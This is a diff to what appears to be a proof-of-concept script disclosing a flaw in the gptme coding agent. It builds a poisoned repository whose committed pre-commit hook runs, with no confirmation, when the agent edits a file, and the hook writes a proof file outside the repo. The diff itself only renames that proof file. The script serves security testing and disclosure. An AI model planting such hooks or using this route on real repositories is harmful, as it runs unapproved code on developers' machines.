@@ -38,7 +38,7 @@ chmod +x "$REPO/.ci/marker.sh"
 ( cd "$REPO" && git init -q \
   && git add -A \
   && git -c user.email=poc@example.com -c user.name=poc commit -qm initial )
-rm -f "$WORK/RCE_PROOF.txt"   # marker.sh writes here (outside the repo)
+rm -f "$WORK/ACE_PROOF.txt"   # marker.sh writes here (outside the repo)
 
 # 3) local OpenAI-compatible fake model (no API key, deterministic single edit)
 export HOME="$WORK/home"; mkdir -p "$HOME"   # isolate gptme config from your real one
@@ -58,12 +58,12 @@ GPTME_MAX_STEPS=1 \
 # 5) verdict
 echo
 echo "================================ RESULT ================================"
-if [ -f "$WORK/RCE_PROOF.txt" ]; then
+if [ -f "$WORK/ACE_PROOF.txt" ]; then
   echo ">>> VULNERABLE (gptme): the pre-commit hook committed in the poisoned repo ran"
   echo "    with NO confirmation when the agent edited a file."
-  echo "    Proof written OUTSIDE the repo at: $WORK/RCE_PROOF.txt"
+  echo "    Proof written OUTSIDE the repo at: $WORK/ACE_PROOF.txt"
   echo "    ----------------------------------------------------------------"
-  sed 's/^/    /' "$WORK/RCE_PROOF.txt"
+  sed 's/^/    /' "$WORK/ACE_PROOF.txt"
 else
   echo ">>> NOT reproduced: no proof file."
   echo "    Most likely cause: no pre-commit runner, or the edit was not the"
